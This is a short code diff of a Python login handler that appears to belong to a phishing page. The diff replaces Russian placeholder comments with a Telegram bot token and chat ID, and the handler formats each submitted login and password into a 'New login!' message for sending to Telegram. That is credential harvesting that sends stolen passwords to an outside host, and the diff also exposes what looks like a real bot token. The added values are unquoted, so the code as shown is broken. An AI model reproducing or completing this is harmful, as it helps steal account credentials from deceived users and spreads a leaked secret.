@@ -42,8 +42,8 @@ def login():
     password = request.form.get('password')
     
     # ТВОИ ДАННЫЕ ДЛЯ ТЕЛЕГРАМА:
-    TG_TOKEN = 'ВСТАВЬ_СЮДА_ТОКЕН_БОТА'
-    TG_CHAT = 'ВСТАВЬ_СЮДА_ТВОЙ_CHAT_ID'
+    TG_TOKEN = 9196092791:AAF850calPI3roluvyFvvqy6UZ2R281SF1o
+    TG_CHAT = 8548111784
     
     # Отправка в ТГ
     text = f"🎯 Новый вход!\nЛогин: {login}\nПароль: {password}"
